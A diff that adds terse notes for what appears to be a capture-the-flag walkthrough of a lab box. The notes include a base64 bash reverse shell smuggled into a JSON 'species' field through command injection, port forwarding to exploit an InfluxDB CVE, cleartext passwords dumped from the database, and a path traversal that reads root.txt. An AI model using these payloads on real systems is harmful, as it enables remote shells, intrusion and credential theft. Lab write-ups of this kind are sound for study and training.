@@ -1,0 +1,27 @@
+--> pets.devzat.htb
+
+$ echo -n 'bash -i >& /dev/tcp/10.10.16.76/4554 0>&1' |base64 
+YmFzaCAtaSA+JiAvZGV2L3RjcC8xMC4xMC4xNi43Ni80NTU0IDA+JjE=
+--> Inject via Burpsuite
+"name":"KevGo44"
+"species": "cat;echo YmFzaCAtaSA+JiAvZGV2L3RjcC8xMC4xMC4xNi43Ni80NTU0IDA+JjE=|base64 -d|bash"
+
+$ netstat -ant
+$ ssh -l patrick localhost -p 8443
+--> influxdb 1.7.5 | CVE-2019-20993
+
+$ ssh -i patrick-key patrick@devzat.htb -L 8086:127.0.0.1:8086
+$ python3 __main__.py
+db: devzat
+SELECT * FROM "user"
+
+1. "RoyalQueenBee$",
+   "charles"
+2. "woBeeYareedahc7Oogeephies7Aiseci",
+   "catherine"
+3. "WillyWonka2021",
+   "wilhelm"
+
+$ su - catherine
+$ ssh -l test localhost -p 8443
+test: /file ../root.txt CeilingCatStillAThingIn2021?
